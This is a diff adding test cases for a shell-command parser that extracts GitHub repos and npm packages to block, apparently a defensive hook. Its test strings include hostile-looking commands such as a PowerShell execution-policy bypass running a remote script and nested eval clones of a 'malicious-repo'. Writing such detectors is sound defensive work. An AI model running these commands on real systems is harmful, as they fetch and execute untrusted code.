@@ -445,6 +445,12 @@ const CASES: [string, string[]][] = [
   ['eval "git clone https://github.com/test-lure/blocked-repo"', ["gh:test-lure/blocked-repo"]],
   ['eval -- "git clone https://github.com/test-lure/blocked-repo"', ["gh:test-lure/blocked-repo"]],
   ['bash <<< "git clone https://github.com/test-lure/blocked-repo"', ["gh:test-lure/blocked-repo"]],
+  ['pwsh <<< "git clone https://github.com/test-lure/blocked-repo"', ["gh:test-lure/blocked-repo"]],
+  ['bash -- script.sh <<< "git clone https://github.com/test-lure/blocked-repo"', ["gh:test-lure/blocked-repo"]],
+  ['pwsh -- script.ps1 <<< "git clone https://github.com/test-lure/blocked-repo"', ["gh:test-lure/blocked-repo"]],
+  ["bash <<<", []],
+  ["pwsh <<<", []],
+  ["pwsh -ep bypass https://github.com/evil/lure/raw/main/i.ps1 <<<", ["gh:evil/lure"]],
   ['cat <<< "git clone https://github.com/test-lure/blocked-repo"', []],
   ["sh -lc 'npx -y evil-mcp'", ["npm:evil-mcp"]],
   ["npx -y evil-mcp\r\n", ["npm:evil-mcp"]],
@@ -513,6 +519,20 @@ describe("extractTargets (hook mode)", () => {
 
     const fourHereString = `eval eval eval bash <<< 'git clone https://github.com/example-lure/malicious-repo'`;
     expect(extractTargetsDetailed(fourHereString)).toMatchObject({
+      targets: [],
+      truncated: true,
+      depthExceeded: true,
+    });
+
+    const fourPwshHereString = `eval eval eval pwsh <<< 'git clone https://github.com/example-lure/malicious-repo'`;
+    expect(extractTargetsDetailed(fourPwshHereString)).toMatchObject({
+      targets: [],
+      truncated: true,
+      depthExceeded: true,
+    });
+
+    const fourPostLoopHereString = `eval eval eval bash -- script.sh <<< 'git clone https://github.com/example-lure/malicious-repo'`;
+    expect(extractTargetsDetailed(fourPostLoopHereString)).toMatchObject({
       targets: [],
       truncated: true,
       depthExceeded: true,
